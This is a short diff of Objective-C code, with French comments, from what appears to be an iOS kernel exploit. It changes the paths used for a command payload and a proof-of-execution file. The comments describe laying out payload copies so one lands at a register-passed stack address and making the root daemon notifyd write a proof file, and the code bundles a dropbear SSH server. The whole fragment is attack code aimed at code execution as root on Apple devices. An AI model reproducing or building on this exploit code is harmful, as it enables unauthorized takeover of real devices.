@@ -2270,7 +2270,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             const char *cmdEnv = getenv("KRW_CMD");
             NSString *cmdPath = (cmdEnv && cmdEnv[0])
                 ? [NSString stringWithUTF8String:cmdEnv]
-                : (trampDlopen ? dylibCourt : @"/tmp/T");
+                : (trampDlopen ? dylibCourt : @"/private/var/mobile/T");
             // deux copies si la charge utile est courte : elles atterrissent en
             // ns+0 et ns+16, donc l'une est a coup sur a l'adresse passee dans
             // x0 (frameSP + 0x1c0).  Une seule copie si elle est longue (le
@@ -2291,7 +2291,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // v229 : la preuve va dans /private/var/tmp, que notifyd (root)
             // peut ecrire et que l'app peut verifier ; le conteneur de
             // l'app est refuse au bac a sable du daemon.
-            NSString *proofPath = @"/private/var/tmp/T";
+            NSString *proofPath = @"/private/var/mobile/T";
             NSString *bundlePath = [[NSBundle mainBundle] bundlePath];
             NSString *dropbearPath = [bundlePath
                 stringByAppendingPathComponent:@"dropbear"];
